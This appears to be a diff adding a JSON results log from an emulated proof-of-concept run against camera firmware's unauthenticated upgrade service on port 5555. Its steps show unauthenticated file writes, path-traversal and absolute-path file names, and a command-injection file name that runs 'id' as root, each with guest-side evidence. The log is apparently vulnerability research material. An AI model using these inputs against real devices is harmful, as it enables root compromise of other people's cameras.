@@ -1,0 +1,197 @@
+{
+  "vm": "B05-07-poc",
+  "kernel": "/home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp",
+  "rootfs_entries": 813,
+  "cpio_bytes": 36921344,
+  "started": "2026-12-29T05:06:20+08:00",
+  "hostfwd": {
+    "5555": 43237,
+    "80": 39015
+  },
+  "steps": [
+    {
+      "step": 0,
+      "guest_netstat_5555": "tcp        0      0 0.0.0.0:5555            0.0.0.0:*               LISTEN      357/upgrade\nopen vou device error!\n: No such file or directory\nDBG_ERR:main.c main[0270] HI_MPI_VO_GetPubAttr0xa00f8010"
+    },
+    {
+      "step": 1,
+      "name": "poc_cwd.txt",
+      "size": 232,
+      "client_md5": "17a75d1bbef333a8090659e6a7491bd7",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 4,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "readlink /proc/$(pidof upgrade)/cwd; ls -l /home/poc_cwd.txt; md5sum /home/poc_cwd.txt; head -c 53 /home/poc_cwd.txt; echo",
+          "output": "open vou device error!\n: No such file or directory\nDBG_ERR:main.c main[0270] HI_MPI_VO_GetPubAttr0xa00f8010\n/home\n-rw-r--r--    1 root     root           232 Dec 28 21:06 \u001b[0;0m/home/poc_cwd.txt\u001b[0m\n17a75d1bbef333a8090659e6a7491bd7  /home/poc_cwd.txt\nPTZOPTICS-B05-07 UNAUTHENTICATED WRITE PROOF via TCP "
+        }
+      ]
+    },
+    {
+      "step": 2,
+      "name": "../home/poc_b05_07_traversal",
+      "size": 232,
+      "client_md5": "17a75d1bbef333a8090659e6a7491bd7",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 4,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "ls -l /home/poc_b05_07_traversal; md5sum /home/poc_b05_07_traversal",
+          "output": "-rw-r--r--    1 root     root           232 Dec 28 21:06 \u001b[0;0m/home/poc_b05_07_traversal\u001b[0m\n17a75d1bbef333a8090659e6a7491bd7  /home/poc_b05_07_traversal"
+        }
+      ]
+    },
+    {
+      "step": 3,
+      "name": "/etc/poc_b05_07_absolute",
+      "size": 232,
+      "client_md5": "17a75d1bbef333a8090659e6a7491bd7",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 4,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "ls -l /etc/poc_b05_07_absolute; md5sum /etc/poc_b05_07_absolute",
+          "output": "-rw-r--r--    1 root     root           232 Dec 28 21:06 \u001b[0;0m/etc/poc_b05_07_absolute\u001b[0m\n17a75d1bbef333a8090659e6a7491bd7  /etc/poc_b05_07_absolute"
+        }
+      ]
+    },
+    {
+      "step": 4,
+      "name": "poc_wrongmd5.txt",
+      "size": 232,
+      "client_md5": "00000000000000000000000000000000",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 5,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "ls -l /home/poc_wrongmd5.txt",
+          "output": "ls: /home/poc_wrongmd5.txt: No such file or directory"
+        }
+      ]
+    },
+    {
+      "step": 5,
+      "name": "x; id > poc_b05_07_cmdin;",
+      "size": 1,
+      "client_md5": "7fc56270e7a70fa81a5935b72eacbe29",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 5,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "cat /home/poc_b05_07_cmdin; ls -l /home/poc_b05_07_cmdin",
+          "output": "uid=0(root) gid=0(root)\n-rw-r--r--    1 root     root            24 Dec 28 21:06 \u001b[0;0m/home/poc_b05_07_cmdin\u001b[0m"
+        }
+      ]
+    },
+    {
+      "step": 6,
+      "name": "../dev/poc_plain.img",
+      "size": 232,
+      "client_md5": "17a75d1bbef333a8090659e6a7491bd7",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 4,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 0.5,
+          "cmd": "ls -l /dev/poc_plain.img; md5sum /dev/poc_plain.img",
+          "output": "-rw-r--r--    1 root     root           232 Dec 28 21:07 \u001b[0;0m/dev/poc_plain.img\u001b[0m\nopen vou device error!\n: No such file or directory\nDBG_ERR:main.c main[0270] HI_MPI_VO_GetPubAttr0xa00f8010\n17a75d1bbef333a8090659e6a7491bd7  /dev/poc_plain.img"
+        }
+      ]
+    },
+    {
+      "step": 7,
+      "name": "../dev/onvif_upgrade_flag",
+      "size": 0,
+      "client_md5": "d41d8cd98f00b204e9800998ecf8427e",
+      "reply1": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 3,
+        "magic": "coco"
+      },
+      "reply2": {
+        "len": 2320,
+        "cmd": "D",
+        "status": 4,
+        "magic": "coco"
+      },
+      "guest_evidence": [
+        {
+          "after_s": 6,
+          "cmd": "ls -l /dev/onvif_upgrade_flag /dev/poc_plain.img; netstat -lntp | grep ':5555 '",
+          "output": "-rw-r--r--    1 root     root             0 Dec 28 21:07 \u001b[0;0m/dev/onvif_upgrade_flag\u001b[0m\n-rw-r--r--    1 root     root           232 Dec 28 21:07 \u001b[0;0m/dev/poc_plain.img\u001b[0m\nopen vou device error!\n: No such file or directory\nDBG_ERR:main.c main[0270] HI_MPI_VO_GetPubAttr0xa00f8010\ntcp        0      0 0.0.0.0:5555            0.0.0.0:*               LISTEN      357/upgrade"
+        }
+      ]
+    }
+  ],
+  "guest_rebooted_after_arming": true,
+  "running_before_stop": false,
+  "qemu_exit": 0,
+  "stopped": "2026-12-29T05:07:30+08:00",
+  "ok": true
+}
